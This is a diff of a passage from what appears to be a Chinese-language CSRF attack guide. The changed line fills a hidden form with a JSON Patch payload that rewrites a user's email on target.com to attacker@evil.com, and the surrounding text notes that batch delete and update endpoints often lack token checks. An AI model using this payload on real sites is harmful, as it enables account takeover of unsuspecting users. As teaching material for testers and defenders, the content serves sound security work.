@@ -43,7 +43,7 @@ ws.onopen = function() {
 <!-- 若后端直接接受POST语义映射到PATCH/DELETE（宽松路由）→ 普通form POST即可 -->
 <!-- JSON PATCH：text/plain + JSON数组体 -->
 <form action="https://target.com/api/user" method="POST" enctype="text/plain">
-  <input name='[{"op":"replace","path":"/email","value":"<EMAIL-REDACTED>"}]' value=''>
+  <input name='[{"op":"replace","path":"/email","value":"attacker@evil.com"}]' value=''>
 </form>
 ```
 **批量/幂等操作：** 搜索支持`?ids=1,2,3`批量删除/更新的GET型接口、`action=delete`参数型接口——批量接口往往遗漏Token校验。
